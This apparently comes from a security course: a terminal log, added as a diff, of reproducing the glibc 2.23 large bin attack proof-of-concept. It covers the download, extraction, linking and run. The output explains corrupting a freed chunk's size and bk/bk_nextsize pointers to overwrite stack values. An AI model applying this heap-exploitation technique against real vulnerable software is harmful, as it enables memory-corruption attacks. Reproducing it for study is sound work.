@@ -1,0 +1,221 @@
+================================================================================
+2B 指定题 原版 Large Bin Attack 示例（旧版 glibc）复现运行日志
+================================================================================
+环境：
+  Windows 侧：下载 deb（PowerShell / Invoke-WebRequest）
+  WSL：Ubuntu-22.04（gcc 11.4.0 / ld 2.38，仅用于编译、链接 .o；系统 glibc 2.35）
+  旧 glibc：Ubuntu 16.04 xenial glibc 2.23-0ubuntu11.3（隔离目录运行，不替换系统 libc）
+日期：2026-12-10
+说明：本日志为真实终端输出拼接：
+  [A] Windows PowerShell 下载 deb 的原始输出；
+  [B] WSL 内解包 / 编译 / 链接 / 运行的原始输出（bash extract_oldglibc.sh + bash build_and_run.sh）。
+================================================================================
+
+=== [A] Windows 侧：下载 Ubuntu 16.04 xenial 的 libc6 / libc6-dev（glibc 2.23）===
+PS> Invoke-WebRequest -Uri 'https://old-releases.ubuntu.com/ubuntu/pool/main/g/glibc/libc6_2.23-0ubuntu11.3_amd64.deb' -OutFile 'F:\软件系统与安全\_exp2_work\2b_assigned\src\oldglibc\downloads\libc6_2.23-0ubuntu11.3_amd64.deb'
+  -> FAILED: 远程服务器返回错误: (404) 未找到。
+PS> Invoke-WebRequest -Uri 'https://launchpad.net/ubuntu/+archive/primary/+files/libc6_2.23-0ubuntu11.3_amd64.deb' -OutFile 'F:\软件系统与安全\_exp2_work\2b_assigned\src\oldglibc\downloads\libc6_2.23-0ubuntu11.3_amd64.deb'
+  -> OK (launchpad)
+  libc6_2.23-0ubuntu11.3_amd64.deb  2589618 bytes
+  sha256 = D7825CA7A85A2A5C12FF653B9ACF7218A86413C79DFE4E52035D63FE1285D642
+
+PS> Invoke-WebRequest -Uri 'https://old-releases.ubuntu.com/ubuntu/pool/main/g/glibc/libc6-dev_2.23-0ubuntu11.3_amd64.deb' -OutFile 'F:\软件系统与安全\_exp2_work\2b_assigned\src\oldglibc\downloads\libc6-dev_2.23-0ubuntu11.3_amd64.deb'
+  -> FAILED: 远程服务器返回错误: (404) 未找到。
+PS> Invoke-WebRequest -Uri 'https://launchpad.net/ubuntu/+archive/primary/+files/libc6-dev_2.23-0ubuntu11.3_amd64.deb' -OutFile 'F:\软件系统与安全\_exp2_work\2b_assigned\src\oldglibc\downloads\libc6-dev_2.23-0ubuntu11.3_amd64.deb'
+  -> OK (launchpad)
+  libc6-dev_2.23-0ubuntu11.3_amd64.deb  2083370 bytes
+  sha256 = B5B9102C8DF4C0FFF770A236C0FEB9AB2D430EBDDB910359927A3A1725C93A37
+
+--- downloads/ directory ---
+
+Name                                  Length
+----                                  ------
+libc6-dev_2.23-0ubuntu11.3_amd64.deb 2083370
+libc6_2.23-0ubuntu11.3_amd64.deb     2589618
+
+=== [B] WSL 侧：从 deb 解包旧 glibc 2.23 -> 编译链接 -> 显式旧 loader 运行 ===
+
+(以下为 bash extract_oldglibc.sh 与 bash build_and_run.sh 的原始终端输出)
+
+=== [1] 检查 deb 文件 ===
+-rwxrwxrwx 1 root root 2083370 Dec 10 19:43 downloads/libc6-dev_2.23-0ubuntu11.3_amd64.deb
+-rwxrwxrwx 1 root root 2589618 Dec 10 19:43 downloads/libc6_2.23-0ubuntu11.3_amd64.deb
+--- sha256 ---
+d7825ca7a85a2a5c12ff653b9acf7218a86413c79dfe4e52035d63fe1285d642  downloads/libc6_2.23-0ubuntu11.3_amd64.deb
+b5b9102c8df4c0fff770a236c0feb9ab2d430ebddb910359927a3a1725c93a37  downloads/libc6-dev_2.23-0ubuntu11.3_amd64.deb
+
+=== [2] 解包 libc6 ===
+total 2532
+-rwxrwxrwx 1 root root   63470 Dec 10 19:44 control.tar.gz
+-rwxrwxrwx 1 root root 2525956 Dec 10 19:44 data.tar.xz
+-rwxrwxrwx 1 root root       4 Dec 10 19:44 debian-binary
+tmp_libc6/lib/x86_64-linux-gnu/ld-2.23.so
+tmp_libc6/lib/x86_64-linux-gnu/ld-linux-x86-64.so.2
+tmp_libc6/lib/x86_64-linux-gnu/libc-2.23.so
+tmp_libc6/lib/x86_64-linux-gnu/libc.so.6
+tmp_libc6/lib/x86_64-linux-gnu/libcidn-2.23.so
+tmp_libc6/lib/x86_64-linux-gnu/libcidn.so.1
+tmp_libc6/lib/x86_64-linux-gnu/libcrypt-2.23.so
+tmp_libc6/lib/x86_64-linux-gnu/libcrypt.so.1
+tmp_libc6/lib64/ld-linux-x86-64.so.2
+tmp_libc6/usr/share/doc/libc6
+tmp_libc6/usr/share/lintian/overrides/libc6
+
+=== [3] 解包 libc6-dev ===
+total 2040
+-rwxrwxrwx 1 root root   12854 Dec 10 19:44 control.tar.gz
+-rwxrwxrwx 1 root root 2070324 Dec 10 19:44 data.tar.xz
+-rwxrwxrwx 1 root root       4 Dec 10 19:44 debian-binary
+tmp_libc6-dev/usr/lib/x86_64-linux-gnu/crt1.o
+tmp_libc6-dev/usr/lib/x86_64-linux-gnu/crti.o
+tmp_libc6-dev/usr/lib/x86_64-linux-gnu/crtn.o
+tmp_libc6-dev/usr/lib/x86_64-linux-gnu/libc.so
+tmp_libc6-dev/usr/lib/x86_64-linux-gnu/libc_nonshared.a
+
+=== [4] 拷贝必要文件到 libc223/ ===
+
+=== [5] 结果 ===
+total 2024
+-rwxrwxrwx 1 root root    1728 Dec 10 19:44 crt1.o
+-rwxrwxrwx 1 root root    1248 Dec 10 19:44 crti.o
+-rwxrwxrwx 1 root root     968 Dec 10 19:44 crtn.o
+-rwxrwxrwx 1 root root  162632 Dec 10 19:44 ld-2.23.so
+-rwxrwxrwx 1 root root     298 Dec 10 19:44 libc.so
+-rwxrwxrwx 1 root root 1868984 Dec 10 19:44 libc.so.6
+-rwxrwxrwx 1 root root   21764 Dec 10 19:44 libc_nonshared.a
+
+--- libc.so 内容（原版链接脚本，含绝对路径，仅作参考）---
+/* GNU ld script
+   Use the shared library, but some functions are only in
+   the static library, so try that secondarily.  */
+OUTPUT_FORMAT(elf64-x86-64)
+GROUP ( /lib/x86_64-linux-gnu/libc.so.6 /usr/lib/x86_64-linux-gnu/libc_nonshared.a  AS_NEEDED ( /lib/x86_64-linux-gnu/ld-linux-x86-64.so.2 ) )
+
+--- 生成适配本目录的 libc.so（链接脚本，相对路径）---
+OUTPUT_FORMAT(elf64-x86-64)
+GROUP ( ./libc.so.6 ./libc_nonshared.a  AS_NEEDED ( ./ld-2.23.so ) )
+
+--- 版本与符号检查 ---
+GNU C Library (Ubuntu GLIBC 2.23-0ubuntu11.3) stable release version 2.23, by Roland McGrath et al.
+readelf: Warning: Separate debug info file /mnt/f/软件系统与安全/_exp2_work/2b_assigned/src/oldglibc/libc223/ld-2.23.so found, but CRC does not match - ignoring
+  Class:                             ELF64
+  Type:                              DYN (Shared object file)
+  Machine:                           Advanced Micro Devices X86-64
+libc223/libc.so.6:  ELF 64-bit LSB shared object, x86-64, version 1 (GNU/Linux), dynamically linked, interpreter /lib64/ld-linux-x86-64.so.2, BuildID[sha1]=30773be8cf5bfed9d910c8473dd44eaab2e705ab, for GNU/Linux 2.6.32, stripped
+libc223/ld-2.23.so: ELF 64-bit LSB shared object, x86-64, version 1 (SYSV), dynamically linked, BuildID[sha1]=98d7bc4313d0d8d5e127e06acf2319829c5ce61d, stripped
+
+--- crt1.o 中与 csu 相关的符号（确认是否需要额外 crtbegin）---
+                 U __libc_csu_fini
+                 U __libc_csu_init
+                 U __libc_start_main
+                 U main
+
+--- libc_nonshared.a 中与 csu 相关的符号 ---
+0000000000000070 T __libc_csu_fini
+0000000000000000 T __libc_csu_init
+stack_chk_fail_local.oS:
+                 U __stack_chk_fail
+0000000000000000 T __stack_chk_fail_local
+
+=== [6] 清理临时解包目录 ===
+done: libc223
+
+=== [B-2] bash build_and_run.sh ===
+
+=== [0] 环境 ===
+PWD=/mnt/f/软件系统与安全/_exp2_work/2b_assigned/src/oldglibc
+gcc (Ubuntu 11.4.0-1ubuntu1~22.04.3) 11.4.0
+GNU ld (GNU Binutils for Ubuntu) 2.38
+x86_64
+
+=== [1] 若 libc223/ 缺失则先解包 ===
+libc223/ 已存在，跳过解包：
+total 2024
+-rwxrwxrwx 1 root root    1728 Dec 10 19:44 crt1.o
+-rwxrwxrwx 1 root root    1248 Dec 10 19:44 crti.o
+-rwxrwxrwx 1 root root     968 Dec 10 19:44 crtn.o
+-rwxrwxrwx 1 root root  162632 Dec 10 19:44 ld-2.23.so
+-rwxrwxrwx 1 root root      97 Dec 10 19:44 libc.so
+-rwxrwxrwx 1 root root 1868984 Dec 10 19:44 libc.so.6
+-rwxrwxrwx 1 root root   21764 Dec 10 19:44 libc_nonshared.a
+
+=== [2] 用现代 gcc 只编译为 .o（不链接，避免 GLIBC_2.34 符号版本需求）===
++ gcc -O0 -g -fno-stack-protector -no-pie -c large_bin_attack_original.c -o large_bin_attack_original.o
+large_bin_attack_original.c: In function ‘main’:
+large_bin_attack_original.c:73:5: warning: ignoring return value of ‘malloc’ declared with attribute ‘warn_unused_result’ [-Wunused-result]
+   73 |     malloc(0x20);
+      |     ^~~~~~~~~~~~
+large_bin_attack_original.c:80:5: warning: ignoring return value of ‘malloc’ declared with attribute ‘warn_unused_result’ [-Wunused-result]
+   80 |     malloc(0x20);
+      |     ^~~~~~~~~~~~
+large_bin_attack_original.c:87:5: warning: ignoring return value of ‘malloc’ declared with attribute ‘warn_unused_result’ [-Wunused-result]
+   87 |     malloc(0x20);
+      |     ^~~~~~~~~~~~
+large_bin_attack_original.c:123:5: warning: ignoring return value of ‘malloc’ declared with attribute ‘warn_unused_result’ [-Wunused-result]
+  123 |     malloc(0x90);
+      |     ^~~~~~~~~~~~
++ set +x
+
+=== [3] 用旧版 crt + 旧版 libc 链接（.interp=./libc223/ld-2.23.so，rpath=$ORIGIN/libc223）===
++ ld -o ../large_bin_attack_original -dynamic-linker ./libc223/ld-2.23.so -rpath '$ORIGIN/libc223' crt1.o crti.o ../large_bin_attack_original.o --start-group libc_nonshared.a -L. -lc --end-group crtn.o
++ set +x
+
+=== [4] 产物检查 ===
+large_bin_attack_original: ELF 64-bit LSB executable, x86-64, version 1 (SYSV), dynamically linked, interpreter ./libc223/ld-2.23.so, for GNU/Linux 2.6.32, with debug_info, not stripped
+--- .interp ---
+  INTERP         0x0000000000000270 0x0000000000400270 0x0000000000400270
+                 0x0000000000000015 0x0000000000000015  R      0x1
+--- NEEDED / RUNPATH ---
+ 0x0000000000000001 (NEEDED)             Shared library: [libc.so.6]
+ 0x000000000000001d (RUNPATH)            Library runpath: [$ORIGIN/libc223]
+--- 二进制里引用的 GLIBC 符号版本（应只有 GLIBC_2.2.5 等旧版本）---
+GLIBC_2.2.5
+
+=== [5] 旧 libc 版本确认 ===
+GNU C Library (Ubuntu GLIBC 2.23-0ubuntu11.3) stable release version 2.23, by Roland McGrath et al.
+
+=== [6] 显式用旧 loader 运行原版 PoC ===
++ ./libc223/ld-2.23.so --library-path libc223 ./large_bin_attack_original
+This file demonstrates large bin attack by writing a large unsigned long value into stack
+In practice, large bin attack is generally prepared for further attacks, such as rewriting the global variable global_max_fast in libc for further fastbin attack
+
+Let's first look at the targets we want to rewrite on stack:
+stack_var1 (0x7ffddcce2928): 0
+stack_var2 (0x7ffddcce2920): 0
+
+Now, we allocate the first large chunk on the heap at: 0x555560a9d000
+And allocate another fastbin chunk in order to avoid consolidating the next large chunk with the first large chunk during the free()
+
+Then, we allocate the second large chunk on the heap at: 0x555560a9d360
+And allocate another fastbin chunk in order to avoid consolidating the next large chunk with the second large chunk during the free()
+
+Finally, we allocate the third large chunk on the heap at: 0x555560a9d7a0
+And allocate another fastbin chunk in order to avoid consolidating the top chunk with the third large chunk during the free()
+
+We free the first and second large chunks now and they will be inserted in the unsorted bin: [ 0x555560a9d360 <--> 0x555560a9d000 ]
+
+Now, we allocate a chunk with a size smaller than the freed first large chunk. This will move the freed second large chunk into the large bin freelist, use parts of the freed first large chunk for allocation, and reinsert the remaining of the freed first large chunk into the unsorted bin: [ 0x555560a9d0a0 ]
+
+Now, we free the third large chunk and it will be inserted in the unsorted bin: [ 0x555560a9d7a0 <--> 0x555560a9d0a0 ]
+
+Now emulating a vulnerability that can overwrite the freed second large chunk's "size" as well as its "bk" and "bk_nextsize" pointers
+Basically, we decrease the size of the freed second large chunk to force malloc to insert the freed third large chunk at the head of the large bin freelist. To overwrite the stack variables, we set "bk" to 16 bytes before stack_var1 and "bk_nextsize" to 32 bytes before stack_var2
+
+Let's malloc again, so the freed third large chunk being inserted into the large bin freelist. During this time, targets should have already been rewritten:
+stack_var1 (0x7ffddcce2928): 0x555560a9d7a0
+stack_var2 (0x7ffddcce2920): 0x555560a9d7a0
++ RC=0
++ set +x
+[退出码] 0
+
+=== [7] 附加证据：loader 实际加载的 libc 是本地旧版 ===
+--- 旧 loader --list（--library-path libc223）---
+	linux-vdso.so.1 =>  (0x0000746042813000)
+	libc.so.6 => libc223/libc.so.6 (0x0000746042036000)
+	./libc223/ld-2.23.so (0x0000746042400000)
+--- LD_DEBUG=libs 关键行 ---
+      1370:	find library=libc.so.6 [0]; searching
+      1370:	  trying file=libc223/libc.so.6
+      1370:	calling init: libc223/libc.so.6
+
+=== [8] 运行结束 ===
